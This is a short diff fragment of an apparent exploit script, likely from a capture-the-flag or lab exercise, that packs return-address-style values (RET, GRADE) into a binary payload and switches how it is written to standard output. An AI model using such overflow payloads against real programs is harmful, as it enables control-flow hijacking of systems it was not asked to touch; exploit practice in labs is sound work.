@@ -18,4 +18,4 @@ payload += struct.pack("<Q", 4)
 payload += struct.pack("<Q", RET)
 payload += struct.pack("<Q", GRADE)
 
-os.write(1, payload)
+sys.stdout.buffer.write(payload)
